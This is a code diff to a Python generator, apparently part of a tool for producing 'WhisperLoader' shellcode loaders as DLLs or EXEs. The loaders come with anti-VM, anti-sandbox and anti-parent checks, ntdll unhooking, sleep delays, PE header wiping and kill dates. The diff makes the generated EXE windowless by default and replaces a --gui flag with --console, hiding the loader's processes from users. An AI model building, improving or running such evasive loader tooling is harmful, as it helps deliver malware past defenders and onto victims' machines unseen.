@@ -64,7 +64,7 @@ examples:
   python3 tools/whispergen.py --shellcode sc.bin --out dist/hardened --seed 42 --anti-vm --anti-parent \\
                          --anti-sandbox --unhook-ntdll --sleep-base 3000 --exports Execute --rename
   python3 tools/whispergen.py --shellcode sc.bin --out dist/exe --seed 42 --exe --no-encrypt --hash-algo fnv1a
-  python3 tools/whispergen.py --shellcode sc.bin -o dist/exe --seed 42 --exe --gui                        # an EXE that opens no console window
+  python3 tools/whispergen.py --shellcode sc.bin -o dist/exe --seed 42 --exe --console                    # a console EXE: each of the three roles opens a console window
   python3 tools/whispergen.py --shellcode sc.bin --preset hardened -o dist/hardened --build               # + cross build + PE scrub
   python3 tools/whispergen.py --shellcode sc.bin --preset baseline -o dist/baseline                      # the unhardened reference
   python3 tools/whispergen.py --pe dist\\hardened\\WhisperLoader.dll                                      # scrub an already-built PE
@@ -644,13 +644,13 @@ def patch_vcproj(text: str, exe_name: str, is_dll: bool, debug: bool, gui: bool 
         block = _replace_once(block, "<GenerateDebugInformation>true</GenerateDebugInformation>", "<GenerateDebugInformation>false</GenerateDebugInformation>")
     text = text.replace(m.group(0), block)
 
-    if gui:                                         # a GUI-subsystem image gets no console; /SUBSYSTEM:WINDOWS alone would look for wWinMain
-        for cfg in ("Debug|x64", "Release|x64"):
+    if not gui:                                     # the template's x64 groups link the windowless default EXE (wmainCRTStartup); a console
+        for cfg in ("Debug|x64", "Release|x64"):    # EXE or a DLL is a console program with the CRT's own entry point
             m = re.search(rf"<ItemDefinitionGroup Condition=\"'\$\(Configuration\)\|\$\(Platform\)'=='{re.escape(cfg)}'\">.*?</ItemDefinitionGroup>", text, re.S)
             if not m:
                 raise RuntimeError(f"vcxproj: {cfg} ItemDefinitionGroup not found")
-            text = text.replace(m.group(0), _replace_once(m.group(0), "<SubSystem>Console</SubSystem>",
-                                 "<SubSystem>Windows</SubSystem>\n      <EntryPointSymbol>wmainCRTStartup</EntryPointSymbol>"))
+            text = text.replace(m.group(0), _replace_once(m.group(0), "<SubSystem>Windows</SubSystem>\n      <EntryPointSymbol>wmainCRTStartup</EntryPointSymbol>",
+                                 "<SubSystem>Console</SubSystem>"))
 
     if is_dll:                                     # before the TargetName insertion, which edits the same two groups
         for cfg in ("Debug|x64", "Release|x64"):
@@ -841,7 +841,8 @@ def render_readme(args, d: dict, argv: list, rename: dict) -> str:
     ]
     L = ["# Generated WhisperLoader project", "",
          "Written by `tools/whispergen.py`: every value below is baked into `WhisperLoader/Generated.h` / `Generated.c`.",
-         "The same command with the same `--seed` reproduces byte-identical files (into an empty directory: remove the old `-o DIR` first).", "",
+         "The same command with the same `--seed` reproduces byte-identical files (into an empty directory: remove the old `-o DIR` first); "
+         "an EXE project generated before the windowless default needs `--console` added to its recorded command.", "",
          "```", "python3 tools/whispergen.py " + " ".join(shlex.quote(a) for a in argv), "```", ""]
     L += ["| setting | value |", "|---|---|"]
     L += [f"| {k} | {v} |" for k, v in rows]
@@ -920,10 +921,8 @@ def build_parser() -> argparse.ArgumentParser:
     o.add_argument("--shellcode", "--bin", metavar="FILE", help="shellcode .bin to embed (non-empty file); omitted: a one-byte ret placeholder")
     fmt = o.add_mutually_exclusive_group()
     fmt.add_argument("--dll", action="store_true", help="emit a DLL (default): the --exports functions, each runs the pipeline once")
-    fmt.add_argument("--exe", action="store_true", help="emit a console executable (wmain) instead of the DLL")
-    o.add_argument("--gui", action="store_true",
-                   help="EXE only: no console window when the program runs (GUI subsystem; wmain kept). Without it each of the "
-                        "three role processes opens a console")
+    fmt.add_argument("--exe", action="store_true", help="emit a windowless executable (wmain) instead of the DLL")
+    o.add_argument("--console", action="store_true", help="EXE only: a console program; each of the three role processes opens a console window")
     o.add_argument("--exports", "--export", metavar="LIST",
                    help="comma-separated DLL export names, each a C identifier that is neither a C keyword nor a windows.h macro; "
                         "each `void NAME(void)` runs the pipeline once (default: Execute)")
@@ -1037,8 +1036,8 @@ def validate(args, parser) -> None:
         fail("--exports only applies to the DLL form (drop --exe)")
     if args.autostart and args.exe:
         fail("--autostart only applies to the DLL form (drop --exe)")
-    if args.gui and not args.exe:
-        fail("--gui only applies to the EXE form (pass --exe)")
+    if args.console and not args.exe:
+        fail("--console only applies to the EXE form (pass --exe)")
     for e in args.exports:
         if not re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]{0,63}", e):
             fail(f"--exports: '{e}' must be a C identifier (letters, digits, underscore; max 64 chars)")
@@ -1163,7 +1162,7 @@ def generate(args, argv=()) -> dict:
         parents=args.parents, unhook_ntdll=int(args.unhook_ntdll), autostart=int(args.autostart and is_dll),
         harden_children=int(not args.no_harden), tnc_timeout_ms=args.timeout, sleep_base_ms=args.sleep_base,
         wipe_headers=int(not args.no_wipe_headers), page_order_random=int(not args.no_page_order),
-        chunk_random=int(not args.no_chunk_random), is_dll=int(is_dll), gui=int(args.gui),
+        chunk_random=int(not args.no_chunk_random), is_dll=int(is_dll), gui=int(args.exe and not args.console),
         sleep_ms=tuple(ms * 1000 for ms in args.sleep), chunk_delay_ms=args.chunk_delay, flip_delay_ms=args.flip_delay,
         os_build=args.os_build, notbefore_ft=args.notbefore, killdate_ft=args.killdate,
         min_uptime=args.min_uptime, min_cpus=args.min_cpus, min_ram_gb=args.min_ram_gb,
@@ -1186,7 +1185,7 @@ def write_outputs(args, d: dict) -> Path:
         proj, root = copy_project(out), out
         vcx = proj / "WhisperLoader.vcxproj"
         text = vcx.read_bytes().decode("utf-8-sig")
-        vcx.write_bytes(patch_vcproj(text, args.exe_base, d["is_dll"] == 1, args.debug, args.gui).encode("utf-8-sig"))
+        vcx.write_bytes(patch_vcproj(text, args.exe_base, d["is_dll"] == 1, args.debug, d["gui"]).encode("utf-8-sig"))
     (proj / "Generated.h").write_text(render_header(d), encoding="utf-8")
     (proj / "Generated.c").write_text(render_source(d), encoding="utf-8")
     (root / "Makefile").write_text(render_makefile(d), encoding="utf-8")
